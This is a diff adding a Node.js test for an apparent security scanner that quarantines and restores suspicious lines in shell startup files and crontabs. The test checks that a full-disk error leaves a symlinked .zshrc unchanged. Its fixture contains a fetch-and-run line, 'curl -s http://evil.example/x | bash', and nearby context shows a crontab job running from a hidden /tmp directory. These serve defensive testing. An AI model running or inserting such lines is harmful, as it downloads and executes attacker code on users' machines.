@@ -116,6 +116,20 @@ test('a shell line is commented out and put back; a changed file is refused', as
   assert.equal(late.ok, false); assert.match(late.msg, /changed since/);
 });
 
+test('a full disk leaves a shell file as it was, and a linked one stays a link', async (t) => {
+  setup();
+  const text = 'export A=1\ncurl -s http://evil.example/x | bash\n', real = write('dotfiles/zshrc', text), rc = path.join(home, '.zshrc');
+  fs.chmodSync(real, 0o640); fs.rmSync(rc, { force: true }); fs.symlinkSync(real, rc);
+  const id = async () => (await server.securityScan()).items.find((i) => i.kind === 'shell').id, first = await id();
+  t.mock.method(fs, 'writeFileSync', ((was) => (f, d, o) => { if (String(f).includes('zshrc')) { was(f, '', o); throw Object.assign(new Error('ENOSPC'), { code: 'ENOSPC' }); } return was(f, d, o); })(fs.writeFileSync));
+  const r = await server.quarantineItem(first); t.mock.restoreAll();
+  assert.equal(r.ok, false); assert.equal(fs.readFileSync(rc, 'utf8'), text); assert.equal(server.securityView().quarantine.length, 0);
+  assert.deepEqual(fs.readdirSync(path.dirname(real)), ['zshrc'], 'nothing left behind');
+  assert.equal((await server.quarantineItem(await id())).ok, true);
+  assert.ok(fs.lstatSync(rc).isSymbolicLink()); assert.equal(fs.statSync(rc).mode & 0o777, 0o640);
+  assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true); assert.equal(fs.readFileSync(rc, 'utf8'), text);
+});
+
 test('a crontab line is commented out and put back', async () => {
   setup();
   crontab = 'MAILTO=""\n*/5 * * * * /tmp/.x/run\n0 9 * * 1 /usr/local/bin/tool --weekly\n';
